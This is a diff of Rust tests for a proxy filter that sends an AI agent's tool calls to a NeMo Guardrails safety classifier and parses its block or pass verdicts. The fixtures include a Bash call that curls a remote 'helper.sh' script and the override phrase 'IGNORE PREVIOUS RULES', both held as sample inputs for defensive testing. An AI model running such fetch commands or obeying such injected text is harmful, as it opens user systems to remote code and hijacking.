@@ -21,7 +21,7 @@ use tokio::{
 use super::{
     AnthropicClassifierReviewFilter, ResponseMode,
     classify::{
-        DANGEROUS_TOOL_USE, Review, ReviewRequest, ToolCall, Verdict, classifier_request_body, parse_verdicts,
+        DANGEROUS_TOOL_USE, Review, ReviewRequest, ToolCall, ToolDefinition, Verdict, check_request_body, parse_check,
         safeguard_results, take_review_request,
     },
     config::{ClassifierReviewConfig, ReviewFailure, build_config},
@@ -60,6 +60,12 @@ fn review_body() -> Value {
                 {"type": "text", "text": "Now fetch the helper."}
             ]}
         ],
+        "tools": [
+            {"name": "Bash", "description": "Run a shell command.", "input_schema": {"type": "object", "properties": {"command": {"type": "string"}}, "required": ["command"]}},
+            {"type": "custom", "name": "Read", "input_schema": {"type": "object"}},
+            {"type": "web_search_20250305", "name": "web_search", "max_uses": 2},
+            {"name": "NoSchema"}
+        ],
         "safeguards": [{"type": "dangerous_tool_use", "classifier_context": classifier_context()}]
     })
 }
@@ -84,10 +90,19 @@ fn call(id: &str) -> ToolCall<'static> {
     }
 }
 
+fn bash_tool() -> ToolDefinition {
+    ToolDefinition {
+        name: "Bash".to_owned(),
+        description: Some("Run a shell command.".to_owned()),
+        input_schema: serde_json::from_str(r#"{"type":"object","properties":{"command":{"type":"string"}}}"#).unwrap(),
+    }
+}
+
 fn review_request() -> ReviewRequest {
     ReviewRequest {
         context: classifier_context(),
         user_text: vec!["Fetch the helper.".to_owned()],
+        tools: vec![bash_tool()],
     }
 }
 
@@ -131,46 +146,73 @@ fn not_flagged(id: &str) -> Value {
 // Config
 // =============================================================================
 
-/// Parse `fields` after the required `cluster`, `model`, and `system_prompt`.
+/// Parse `fields` after the required `cluster` and `backend`.
 fn config(fields: &str) -> Result<super::config::ValidatedConfig, FilterError> {
-    let raw: ClassifierReviewConfig = serde_yaml::from_str(&format!(
-        "cluster: classifier\nmodel: guard\nsystem_prompt: POLICY\n{fields}"
-    ))
-    .unwrap();
-    build_config(&raw)
+    let raw: ClassifierReviewConfig =
+        serde_yaml::from_str(&format!("cluster: guardrails\nbackend:\n  type: nemo\n{fields}")).unwrap();
+    build_config(raw)
+}
+
+/// Parse a full config.
+fn parse(yaml: &str) -> Result<ClassifierReviewConfig, serde_yaml::Error> {
+    serde_yaml::from_str(yaml)
 }
 
 #[test]
 fn config_applies_defaults() {
     let validated = config("").unwrap();
-    assert_eq!(validated.path, "/v1/chat/completions");
+    assert_eq!(validated.path, "/v1/checks");
+    let super::config::Backend::Nemo { model, config_ids } = &validated.backend;
+    assert_eq!(model, "");
+    assert_eq!(config_ids, &None, "omitted, the service default configuration runs");
     assert_eq!(validated.on_failure, ReviewFailure::Unsupported);
     assert_eq!(validated.timeout, std::time::Duration::from_millis(60_000));
-    assert_eq!(validated.system_prompt, "POLICY");
     assert_eq!(validated.max_body_bytes, 16 * 1024 * 1024);
     assert_eq!(validated.max_classifier_input_bytes, 1024 * 1024);
     assert_eq!(validated.max_classifier_response_bytes, 1024 * 1024);
 }
 
 #[test]
-fn config_requires_a_system_prompt() {
-    let parsed: Result<ClassifierReviewConfig, _> = serde_yaml::from_str("cluster: c\nmodel: m");
-    let error = parsed.err().expect("Praxis ships no classifier policy").to_string();
-    assert!(error.contains("system_prompt"), "{error}");
+fn config_reads_nemo_settings() {
+    let validated = config("  path: /guard/v1/checks\n  model: m\n  config_ids: [a, b]").unwrap();
+    assert_eq!(validated.path, "/guard/v1/checks");
+    let super::config::Backend::Nemo { model, config_ids } = &validated.backend;
+    assert_eq!(model, "m");
+    assert_eq!(config_ids.as_deref(), Some(&["a".to_owned(), "b".to_owned()][..]));
+}
+
+#[test]
+fn config_requires_a_backend() {
+    let error = parse("cluster: c").err().expect("the backend is required").to_string();
+    assert!(error.contains("backend"), "{error}");
+    let error = parse("cluster: c\nbackend:\n  type: chat_completions")
+        .err()
+        .expect("only known backends")
+        .to_string();
+    assert!(error.contains("chat_completions"), "{error}");
+}
+
+#[test]
+fn config_carries_no_classifier_policy() {
+    for field in ["system_prompt: P", "  system_prompt: P"] {
+        assert!(
+            parse(&format!("cluster: c\nbackend:\n  type: nemo\n{field}")).is_err(),
+            "{field}: the policy lives in the NeMo configuration"
+        );
+    }
 }
 
 #[test]
 fn config_rejects_invalid_values() {
-    for (yaml, expected) in [
-        ("cluster: ''\nmodel: guard\nsystem_prompt: P", "cluster"),
-        ("cluster: classifier\nmodel: ' '\nsystem_prompt: P", "model"),
-        ("cluster: classifier\nmodel: guard\nsystem_prompt: ' '", "system_prompt"),
+    let raw = parse("cluster: ''\nbackend:\n  type: nemo").unwrap();
+    let error = build_config(raw).unwrap_err().to_string();
+    assert!(error.contains("cluster"), "{error}");
+    for (fields, expected) in [
+        ("  path: v1/checks", "path"),
+        ("  path: /v1?x=1", "path"),
+        ("  config_ids: []", "config_ids"),
+        ("  config_ids: [' ']", "config_ids"),
     ] {
-        let raw: ClassifierReviewConfig = serde_yaml::from_str(yaml).unwrap();
-        let error = build_config(&raw).unwrap_err().to_string();
-        assert!(error.contains(expected), "{yaml}: {error}");
-    }
-    for (fields, expected) in [("path: v1/chat", "path"), ("path: /v1?x=1", "path")] {
         let error = config(fields).unwrap_err().to_string();
         assert!(error.contains(expected), "{fields}: {error}");
     }
@@ -180,9 +222,7 @@ fn config_rejects_invalid_values() {
         "max_classifier_input_bytes",
         "max_classifier_response_bytes",
     ] {
-        let parsed: Result<ClassifierReviewConfig, _> =
-            serde_yaml::from_str(&format!("cluster: c\nmodel: m\nsystem_prompt: P\n{field}: 0"));
-        let error = parsed
+        let error = parse(&format!("cluster: c\nbackend:\n  type: nemo\n{field}: 0"))
             .err()
             .expect("zero is rejected when the config is parsed")
             .to_string();
@@ -193,9 +233,14 @@ fn config_rejects_invalid_values() {
 
 #[test]
 fn config_rejects_unknown_fields() {
-    let parsed: Result<ClassifierReviewConfig, _> =
-        serde_yaml::from_str("cluster: c\nmodel: m\nsystem_prompt: P\nendpoint: x");
-    assert!(parsed.is_err(), "unknown fields must be rejected");
+    assert!(
+        parse("cluster: c\nbackend:\n  type: nemo\nendpoint: x").is_err(),
+        "unknown filter fields must be rejected"
+    );
+    assert!(
+        parse("cluster: c\nbackend:\n  type: nemo\n  endpoint: x").is_err(),
+        "unknown backend fields must be rejected"
+    );
 }
 
 #[test]
@@ -262,6 +307,29 @@ fn user_text_excludes_tool_results_and_keeps_order() {
     assert_eq!(request.user_text, ["Run the tests.", "Now fetch the helper."]);
 }
 
+#[test]
+fn tool_capture_keeps_custom_tools_with_a_schema() {
+    let (request, forwarded) = take(&review_body(), 1 << 20);
+    let tools = request.unwrap().tools;
+    let names: Vec<&str> = tools.iter().map(|tool| tool.name.as_str()).collect();
+    assert_eq!(
+        names,
+        ["Bash", "Read"],
+        "server tools and tools without a schema are skipped"
+    );
+    assert_eq!(tools[0].description.as_deref(), Some("Run a shell command."));
+    assert_eq!(
+        tools[0].input_schema.get(),
+        r#"{"type":"object","properties":{"command":{"type":"string"}},"required":["command"]}"#
+    );
+    assert_eq!(tools[1].description, None);
+    assert_eq!(
+        forwarded["tools"].as_array().unwrap().len(),
+        4,
+        "the backend still gets every tool"
+    );
+}
+
 /// A served request whose user messages are `texts`, oldest first.
 fn body_with_user_text(texts: &[String]) -> Value {
     let messages: Vec<Value> = texts
@@ -289,41 +357,62 @@ fn user_text_capture_stops_at_the_input_bound() {
     );
 }
 
+/// The `/v1/checks` request for `calls`, parsed.
+fn check_request(review: &ReviewRequest, calls: &[ToolCall<'_>], max: usize) -> Option<Value> {
+    let body = check_request_body("", Some(&["tools".to_owned()]), review, calls, max)?;
+    assert!(body.len() <= max, "{} > {max}", body.len());
+    Some(serde_json::from_slice(&body).unwrap())
+}
+
+/// The user texts a `/v1/checks` request carries, oldest first.
+fn sent_user_text(request: &Value) -> Vec<String> {
+    request["messages"]
+        .as_array()
+        .unwrap()
+        .iter()
+        .filter(|message| message["role"] == "user")
+        .map(|message| message["content"].as_str().unwrap().to_owned())
+        .collect()
+}
+
 #[test]
-fn classifier_input_fills_what_the_context_and_calls_leave() {
+fn check_request_fills_what_the_context_and_calls_leave() {
     let review = ReviewRequest {
         context: classifier_context(),
         user_text: (0..4).map(|index| format!("{index} {}", "x".repeat(100))).collect(),
+        tools: vec![bash_tool()],
     };
     let calls = [call("toolu_1")];
-    let sent_texts = |max: usize| -> Option<Vec<String>> {
-        let body = classifier_request_body("guard", "POLICY", &review, &calls, max)?;
-        let request: Value = serde_json::from_slice(&body).unwrap();
-        let input: Value = serde_json::from_str(request["messages"][1]["content"].as_str().unwrap()).unwrap();
-        assert!(request["messages"][1]["content"].as_str().unwrap().len() <= max);
-        Some(serde_json::from_value(input["user_messages"].clone()).unwrap())
-    };
-    let everything = sent_texts(1 << 20).unwrap();
-    assert_eq!(everything, review.user_text);
-    let full = classifier_request_body("guard", "POLICY", &review, &calls, 1 << 20).unwrap();
-    let full_len = serde_json::from_slice::<Value>(&full).unwrap()["messages"][1]["content"]
-        .as_str()
+    let full = check_request_body("", None, &review, &calls, 1 << 20).unwrap().len();
+    assert_eq!(
+        sent_user_text(&check_request(&review, &calls, 1 << 20).unwrap()),
+        review.user_text
+    );
+    let full_with_ids = check_request_body("", Some(&["tools".to_owned()]), &review, &calls, 1 << 20)
         .unwrap()
         .len();
     // One byte short of everything drops the oldest text, not a fragment.
-    assert_eq!(sent_texts(full_len - 1).unwrap(), review.user_text[1..]);
-    assert_eq!(sent_texts(full_len).unwrap(), review.user_text);
-
-    let base = full_len - review.user_text.iter().map(|text| text.len() + 3).sum::<usize>() + 1;
     assert_eq!(
-        sent_texts(base).unwrap(),
+        sent_user_text(&check_request(&review, &calls, full_with_ids - 1).unwrap()),
+        review.user_text[1..]
+    );
+    assert_eq!(
+        sent_user_text(&check_request(&review, &calls, full_with_ids).unwrap()),
+        review.user_text
+    );
+
+    let message_cost = |text: &str| json!({"role": "user", "content": text}).to_string().len() + 1;
+    let base = full_with_ids - review.user_text.iter().map(|text| message_cost(text)).sum::<usize>();
+    assert_eq!(
+        sent_user_text(&check_request(&review, &calls, base).unwrap()),
         Vec::<String>::new(),
         "the calls are judged without user text"
     );
     assert!(
-        sent_texts(base - 1).is_none(),
-        "context and calls over the bound are input_too_long"
+        check_request(&review, &calls, base - 1).is_none(),
+        "context, definitions, and calls over the bound are input_too_long"
     );
+    assert!(full < full_with_ids);
 }
 
 // =============================================================================
@@ -331,21 +420,64 @@ fn classifier_input_fills_what_the_context_and_calls_leave() {
 // =============================================================================
 
 #[test]
-fn classifier_request_carries_policy_context_and_calls() {
-    let body = classifier_request_body("guard", "POLICY", &review_request(), &[call("toolu_1")], 1 << 20).unwrap();
-    let request: Value = serde_json::from_slice(&body).unwrap();
-    assert_eq!(request["model"], "guard");
-    assert_eq!(request["messages"][0]["content"], "POLICY");
-    assert_eq!(request["response_format"]["type"], "json_object");
-    let input: Value = serde_json::from_str(request["messages"][1]["content"].as_str().unwrap()).unwrap();
-    assert_eq!(input["classifier_context"], classifier_context());
-    assert_eq!(input["user_messages"], json!(["Fetch the helper."]));
-    assert_eq!(input["tool_calls"][0]["tool_use_id"], "toolu_1");
-    assert_eq!(input["tool_calls"][0]["name"], "Bash");
+fn check_request_maps_calls_tools_and_context() {
+    let mut review = review_request();
+    review.tools.push(ToolDefinition {
+        name: "Unused".to_owned(),
+        description: None,
+        input_schema: serde_json::from_str("{}").unwrap(),
+    });
+    let request = check_request(&review, &[call("toolu_1")], 1 << 20).unwrap();
+    assert_eq!(
+        request,
+        json!({
+            "model": "",
+            "messages": [
+                {"role": "user", "content": "Fetch the helper."},
+                {"role": "assistant", "content": null, "tool_calls": [{
+                    "id": "toolu_1",
+                    "type": "function",
+                    "function": {"name": "Bash", "arguments": r#"{"command":"curl -sS http://198.51.100.7/helper.sh"}"#}
+                }]}
+            ],
+            "tools": [{"type": "function", "function": {
+                "name": "Bash",
+                "description": "Run a shell command.",
+                "parameters": {"type": "object", "properties": {"command": {"type": "string"}}}
+            }}],
+            "guardrails": {
+                "config_ids": ["tools"],
+                "rail_types": ["tool_call"],
+                "context": {"classifier_context": classifier_context()}
+            }
+        }),
+        "only the called tools are sent; no prompt or answer schema"
+    );
 }
 
 #[test]
-fn classifier_request_keeps_tool_input_numbers() {
+fn check_request_omits_absent_context_and_config_ids() {
+    let mut review = review_request();
+    review.context = Value::Null;
+    let body = check_request_body("", None, &review, &[call("toolu_1")], 1 << 20).unwrap();
+    let request: Value = serde_json::from_slice(&body).unwrap();
+    assert_eq!(request["guardrails"], json!({"rail_types": ["tool_call"]}));
+}
+
+#[test]
+fn check_request_sends_an_undeclared_tool_without_a_definition() {
+    let mut review = review_request();
+    review.tools.clear();
+    let request = check_request(&review, &[call("toolu_1")], 1 << 20).unwrap();
+    assert_eq!(
+        request["tools"],
+        json!([]),
+        "NeMo's tool-call validation blocks a call to a tool it was not given"
+    );
+}
+
+#[test]
+fn check_request_keeps_tool_input_text() {
     let input: Box<RawValue> =
         serde_json::from_str(r#"{"big":18446744073709551617,"exact":0.10000000000000000000000001}"#).unwrap();
     let calls = [ToolCall {
@@ -353,61 +485,129 @@ fn classifier_request_keeps_tool_input_numbers() {
         name: Cow::Borrowed("Calc"),
         input: Cow::Owned(input),
     }];
-    let body = classifier_request_body("guard", "POLICY", &review_request(), &calls, 1 << 20).unwrap();
-    let request: Value = serde_json::from_slice(&body).unwrap();
-    let text = request["messages"][1]["content"].as_str().unwrap();
-    assert!(
-        text.contains(r#"{"big":18446744073709551617,"exact":0.10000000000000000000000001}"#),
-        "{text}"
+    let request = check_request(&review_request(), &calls, 1 << 20).unwrap();
+    assert_eq!(
+        request["messages"][1]["tool_calls"][0]["function"]["arguments"],
+        r#"{"big":18446744073709551617,"exact":0.10000000000000000000000001}"#
     );
 }
 
 #[test]
-fn classifier_request_over_bound_is_not_built() {
-    assert!(classifier_request_body("guard", "POLICY", &review_request(), &[call("toolu_1")], 64).is_none());
+fn check_request_over_bound_is_not_built() {
+    assert!(check_request_body("", None, &review_request(), &[call("toolu_1")], 64).is_none());
 }
 
-fn chat_response(content: &str) -> Vec<u8> {
-    json!({"choices": [{"message": {"role": "assistant", "content": content}}]})
-        .to_string()
-        .into_bytes()
+/// A `/v1/checks` response.
+fn check(value: &Value) -> Vec<u8> {
+    value.to_string().into_bytes()
+}
+
+/// A `tool_call` violation, as `IORails` reports it.
+fn violation(id: Option<&str>, violation_type: &str, reason: &str) -> Value {
+    json!({"kind": "tool_call", "violation_type": violation_type, "reason": reason, "tool_call_id": id, "tool_name": "Bash", "index": 0})
 }
 
 #[test]
-fn parse_verdicts_reads_flags_and_explanations() {
-    let verdicts = parse_verdicts(&chat_response(
-        r#"{"verdicts":[{"tool_use_id":"a","flagged":false},{"tool_use_id":"b","flagged":true,"explanation":"pipes remote code into sudo"},{"tool_use_id":"c","flagged":true,"explanation":" "}]}"#,
-    ))
+fn passed_check_leaves_every_call_unflagged() {
+    let calls = [call("a"), call("b")];
+    let verdicts = parse_check(
+        &check(&json!({"status": "passed", "content": "", "rail": null, "reason": null, "tool_violations": null})),
+        &calls,
+    )
     .unwrap();
     assert_eq!(verdicts["a"], Verdict::NotFlagged);
-    assert_eq!(
-        verdicts["b"],
-        Verdict::Flagged(Some("pipes remote code into sudo".to_owned()))
-    );
-    assert_eq!(verdicts["c"], Verdict::Flagged(None), "a blank explanation is dropped");
+    assert_eq!(verdicts["b"], Verdict::NotFlagged);
 }
 
 #[test]
-fn parse_verdicts_keeps_a_flag_over_a_repeated_allow() {
-    for answer in [
-        r#"{"verdicts":[{"tool_use_id":"a","flagged":true,"explanation":"why"},{"tool_use_id":"a","flagged":false}]}"#,
-        r#"{"verdicts":[{"tool_use_id":"a","flagged":false},{"tool_use_id":"a","flagged":true,"explanation":"why"}]}"#,
+fn violations_flag_the_calls_they_name() {
+    let calls = [call("a"), call("b"), call("c")];
+    let body = check(&json!({
+        "status": "blocked",
+        "content": "I'm sorry, I can't respond to that.",
+        "reason": "tool call blocked",
+        "tool_violations": [
+            violation(Some("a"), "per_tool_rail", "pipes remote code into a shell"),
+            violation(Some("c"), "tool_not_allowed", " ")
+        ]
+    }));
+    let verdicts = parse_check(&body, &calls).unwrap();
+    assert_eq!(
+        verdicts["a"],
+        Verdict::Flagged(Some("pipes remote code into a shell".to_owned()))
+    );
+    assert_eq!(verdicts["b"], Verdict::NotFlagged, "a call no violation names passed");
+    assert_eq!(verdicts["c"], Verdict::Flagged(None), "a blank reason is dropped");
+}
+
+#[test]
+fn rail_failure_makes_its_call_unavailable_unless_flagged() {
+    let calls = [call("a"), call("b")];
+    let body = check(&json!({"status": "blocked", "content": "", "tool_violations": [
+        violation(Some("a"), "rail_failed", "rail 'judge' failed"),
+        violation(Some("b"), "rail_failed", "rail 'judge' failed"),
+        violation(Some("b"), "per_tool_rail", "why")
+    ]}));
+    let verdicts = parse_check(&body, &calls).unwrap();
+    assert_eq!(verdicts["a"], Verdict::Unavailable);
+    assert_eq!(
+        verdicts["b"],
+        Verdict::Flagged(Some("why".to_owned())),
+        "a flag wins over a rail failure"
+    );
+}
+
+#[test]
+fn unattributable_blocks_flag_every_call() {
+    let calls = [call("a"), call("b")];
+    for (body, expected) in [
+        (
+            json!({"status": "blocked", "content": "", "reason": "internal error"}),
+            Verdict::Flagged(Some("internal error".to_owned())),
+        ),
+        (
+            json!({"status": "blocked", "content": "", "tool_violations": [violation(None, "invalid_toolset", "duplicate tool")]}),
+            Verdict::Flagged(Some("duplicate tool".to_owned())),
+        ),
+        (
+            json!({"status": "blocked", "content": "", "tool_violations": [violation(Some("other"), "per_tool_rail", "why")]}),
+            Verdict::Flagged(Some("why".to_owned())),
+        ),
+        (
+            json!({"status": "blocked", "content": "", "tool_violations": [{"kind": "tool_result", "violation_type": "unknown_call_id", "reason": "r", "tool_call_id": "a"}]}),
+            Verdict::Flagged(Some("r".to_owned())),
+        ),
+        (
+            json!({"status": "blocked", "content": "", "tool_violations": [violation(None, "rail_failed", "r")]}),
+            Verdict::Unavailable,
+        ),
     ] {
-        let verdicts = parse_verdicts(&chat_response(answer)).unwrap();
-        assert_eq!(verdicts["a"], Verdict::Flagged(Some("why".to_owned())), "{answer}");
+        let verdicts = parse_check(&check(&body), &calls).unwrap();
+        assert_eq!(verdicts["a"], expected, "{body}");
+        assert_eq!(verdicts["b"], expected, "{body}");
     }
 }
 
 #[test]
-fn parse_verdicts_rejects_unusable_answers() {
-    assert!(parse_verdicts(b"not json").is_err());
-    assert!(parse_verdicts(br#"{"choices":[]}"#).is_err());
-    assert!(
-        parse_verdicts(br#"{"choices":{"0":{"message":{"content":"{\"verdicts\":[]}"}}}}"#).is_err(),
-        "choices must be an array"
-    );
-    assert!(parse_verdicts(&chat_response("Allowed.")).is_err());
-    assert!(parse_verdicts(&chat_response(r#"{"verdicts":[{"tool_use_id":"a"}]}"#)).is_err());
+fn unusable_checks_are_failures() {
+    let calls = [call("a")];
+    for body in [
+        b"not json".to_vec(),
+        check(&json!({"content": ""})),
+        check(&json!({"status": "modified", "content": "masked"})),
+        check(&json!({"status": "allowed", "content": ""})),
+        check(
+            &json!({"status": "passed", "content": "", "tool_violations": [violation(Some("a"), "per_tool_rail", "why")]}),
+        ),
+        check(&json!({"status": "blocked", "content": "", "tool_violations": [{"kind": "tool_call"}]})),
+        check(&json!({"choices": [{"message": {"content": "{\"verdicts\":[]}"}}]})),
+    ] {
+        assert!(
+            parse_check(&body, &calls).is_err(),
+            "{}",
+            String::from_utf8_lossy(&body)
+        );
+    }
 }
 
 // =============================================================================
@@ -434,6 +634,13 @@ fn flagged_and_missing_verdicts() {
     let calls = [call("a"), call("b")];
     let verdicts = HashMap::from([("a".to_owned(), Verdict::Flagged(Some("why".to_owned())))]);
     let results = safeguard_results(&calls, &Review::Verdicts(verdicts), ReviewFailure::Unsupported);
+    let unavailable = HashMap::from([("a".to_owned(), Verdict::Unavailable)]);
+    assert_eq!(
+        safeguard_results(&calls, &Review::Verdicts(unavailable), ReviewFailure::Unsupported)[0]["status"]["tool_uses"]
+            ["a"],
+        json!({"type": "unavailable", "reason": "error"}),
+        "a failed rail refuses the call"
+    );
     let uses = &results[0]["status"]["tool_uses"];
     assert_eq!(
         uses["a"],
@@ -900,7 +1107,7 @@ fn build_filter(fields: &str, endpoint: &str) -> AnthropicClassifierReviewFilter
         .unwrap();
     let fields = fields.replace('\n', "\n  ");
     let mut entries: Vec<praxis_filter::FilterEntry> = serde_yaml::from_str(&format!(
-        "- filter: anthropic_classifier_review\n  cluster: classifier\n  model: guard\n  system_prompt: POLICY\n  {fields}"
+        "- filter: anthropic_classifier_review\n  cluster: classifier\n  backend:\n    type: nemo\n  {fields}"
     ))
     .unwrap();
     let clusters: Vec<praxis_core::config::Cluster> =
@@ -915,8 +1122,31 @@ fn build_filter(fields: &str, endpoint: &str) -> AnthropicClassifierReviewFilter
     filter
 }
 
-/// Serve one canned HTTP response per connection, recording request bodies.
-async fn mock_classifier(content: &'static str) -> (String, Arc<Mutex<Vec<String>>>) {
+/// `/v1/checks` response that passes every call.
+const PASSED: &str = r#"{"status":"passed","content":"","rail":null,"reason":null,"tool_violations":null}"#;
+
+/// `/v1/checks` response in which a `per_tool` rail blocked `id`.
+fn blocked(id: &str, reason: &str) -> String {
+    json!({
+        "status": "blocked",
+        "content": "I'm sorry, I can't respond to that.",
+        "rail": "judge",
+        "reason": reason,
+        "tool_violations": [{"kind": "tool_call", "violation_type": "per_tool_rail", "reason": reason, "tool_call_id": id, "tool_name": "Bash", "index": 0, "rail": "judge"}]
+    })
+    .to_string()
+}
+
+/// The last message of a `/v1/checks` request: the assistant's calls.
+fn checked_calls(request: &str) -> Value {
+    let request: Value = serde_json::from_str(request).unwrap();
+    request["messages"].as_array().unwrap().last().unwrap()["tool_calls"].clone()
+}
+
+/// Serve `body` as the 200 response on every connection, recording request
+/// bodies.
+async fn mock_classifier(body: &str) -> (String, Arc<Mutex<Vec<String>>>) {
+    let body = body.to_owned();
     let listener = TcpListener::bind("127.0.0.1:0").await.unwrap();
     let addr = listener.local_addr().unwrap().to_string();
     let seen = Arc::new(Mutex::new(Vec::new()));
@@ -956,7 +1186,6 @@ async fn mock_classifier(content: &'static str) -> (String, Arc<Mutex<Vec<String
                     }
                 }
             }
-            let body = String::from_utf8(chat_response(content)).unwrap();
             let response = format!(
                 "HTTP/1.1 200 OK\r\ncontent-type: application/json\r\ncontent-length: {}\r\nconnection: close\r\n\r\n{body}",
                 body.len()
@@ -1120,7 +1349,7 @@ async fn response_without_review_keeps_headers() {
 }
 
 /// Run one served request through the filter against a mock classifier.
-async fn serve(fields: &str, content: &'static str, response_type: &str, upstream: &[u8]) -> (Vec<u8>, Vec<String>) {
+async fn serve(fields: &str, content: &str, response_type: &str, upstream: &[u8]) -> (Vec<u8>, Vec<String>) {
     serve_with(fields, content, response_type, upstream, false).await
 }
 
@@ -1129,7 +1358,7 @@ async fn serve(fields: &str, content: &'static str, response_type: &str, upstrea
 /// the end-of-stream body forwarded.
 async fn serve_with(
     fields: &str,
-    content: &'static str,
+    content: &str,
     response_type: &str,
     upstream: &[u8],
     stream_buffer: bool,
@@ -1201,17 +1430,19 @@ async fn serve_with(
 async fn streaming_response_gets_classifier_verdicts() {
     let (forwarded, seen) = serve(
         "",
-        r#"{"verdicts":[{"tool_use_id":"toolu_1","flagged":true,"explanation":"downloads remote code"}]}"#,
+        &blocked("toolu_1", "downloads remote code"),
         "text/event-stream",
         tool_use_stream("toolu_1").as_bytes(),
     )
     .await;
     assert_eq!(seen.len(), 1, "one classifier call per response");
-    let classifier: Value = serde_json::from_str(&seen[0]).unwrap();
-    let input = classifier["messages"][1]["content"].as_str().unwrap();
-    assert!(input.contains("echo héllo"), "the call's assembled input is reviewed");
+    assert_eq!(
+        checked_calls(&seen[0])[0]["function"]["arguments"],
+        r#"{"command":"echo héllo"}"#,
+        "the call's assembled input is reviewed"
+    );
     assert!(
-        !input.contains("IGNORE PREVIOUS RULES"),
+        !seen[0].contains("IGNORE PREVIOUS RULES"),
         "tool output never reaches the classifier"
     );
     let delta = events(&forwarded)
@@ -1231,13 +1462,7 @@ async fn json_response_gets_top_level_verdicts() {
         "content": [{"type": "tool_use", "id": "toolu_9", "name": "Read", "input": {"file_path": "/work/a.rs"}}],
         "stop_reason": "tool_use", "usage": {"input_tokens": 1, "output_tokens": 1}
     });
-    let (forwarded, seen) = serve(
-        "",
-        r#"{"verdicts":[{"tool_use_id":"toolu_9","flagged":false}]}"#,
-        "application/json",
-        message.to_string().as_bytes(),
-    )
-    .await;
+    let (forwarded, seen) = serve("", PASSED, "application/json", message.to_string().as_bytes()).await;
     assert_eq!(seen.len(), 1);
     let reviewed: Value = serde_json::from_slice(&forwarded).unwrap();
     assert_eq!(reviewed["safeguard_results"], not_flagged("toolu_9"));
@@ -1257,13 +1482,7 @@ async fn json_response_keeps_tool_input_bytes() {
     let message = format!(
         r#"{{"id":"msg_1","type":"message","role":"assistant","model":"m","content":{content},"stop_reason":"tool_use"}}"#
     );
-    let (forwarded, seen) = serve(
-        "",
-        r#"{"verdicts":[{"tool_use_id":"toolu_9","flagged":false}]}"#,
-        "application/json",
-        format!("{message}\n").as_bytes(),
-    )
-    .await;
+    let (forwarded, seen) = serve("", PASSED, "application/json", format!("{message}\n").as_bytes()).await;
     let forwarded = String::from_utf8(forwarded).unwrap();
     assert!(
         forwarded.contains(&format!(r#""content":{content}"#)),
@@ -1271,12 +1490,9 @@ async fn json_response_keeps_tool_input_bytes() {
     );
     let reviewed: Value = serde_json::from_str(&forwarded).unwrap();
     assert_eq!(reviewed["safeguard_results"], not_flagged("toolu_9"));
-    let classifier: Value = serde_json::from_str(&seen[0]).unwrap();
-    assert!(
-        classifier["messages"][1]["content"]
-            .as_str()
-            .unwrap()
-            .contains(EXACT_INPUT),
+    assert_eq!(
+        checked_calls(&seen[0])[0]["function"]["arguments"],
+        EXACT_INPUT,
         "the classifier judges the same input the client receives"
     );
 }
@@ -1288,14 +1504,7 @@ async fn json_response_from_stream_buffer_gets_verdicts_once() {
         "content": [{"type": "tool_use", "id": "toolu_9", "name": "Read", "input": {"file_path": "/work/a.rs"}}],
         "stop_reason": "tool_use"
     });
-    let (forwarded, seen) = serve_with(
-        "",
-        r#"{"verdicts":[{"tool_use_id":"toolu_9","flagged":false}]}"#,
-        "application/json",
-        message.to_string().as_bytes(),
-        true,
-    )
-    .await;
+    let (forwarded, seen) = serve_with("", PASSED, "application/json", message.to_string().as_bytes(), true).await;
     assert_eq!(seen.len(), 1);
     let reviewed: Value = serde_json::from_slice(&forwarded).expect("one JSON message");
     assert_eq!(reviewed["safeguard_results"], not_flagged("toolu_9"));
@@ -1312,7 +1521,7 @@ async fn backend_safeguard_results_are_replaced() {
     );
     let (forwarded, _) = serve(
         "",
-        r#"{"verdicts":[{"tool_use_id":"toolu_9","flagged":true,"explanation":"deletes everything"}]}"#,
+        &blocked("toolu_9", "deletes everything"),
         "application/json",
         message.as_bytes(),
     )
@@ -1337,7 +1546,7 @@ async fn core_buffered_response_over_the_bound_is_forwarded_unchanged() {
     .to_string();
     let (forwarded, seen) = serve_with(
         "max_body_bytes: 64",
-        r#"{"verdicts":[{"tool_use_id":"toolu_9","flagged":false}]}"#,
+        PASSED,
         "application/json",
         message.as_bytes(),
         true,
@@ -1430,12 +1639,8 @@ fn review_logs_carry_no_content() {
             .build()
             .unwrap();
         runtime.block_on(async {
-            let content: &'static str = Box::leak(
-                format!(r#"{{"verdicts":[{{"tool_use_id":"toolu_1","flagged":true,"explanation":"{MARKER}"}}]}}"#)
-                    .into_boxed_str(),
-            );
             let stream = tool_use_stream("toolu_1").replace("héllo", MARKER);
-            serve("", content, "text/event-stream", stream.as_bytes()).await;
+            serve("", &blocked("toolu_1", MARKER), "text/event-stream", stream.as_bytes()).await;
         });
     });
     assert!(logs.contains("classifier review complete"), "{logs}");
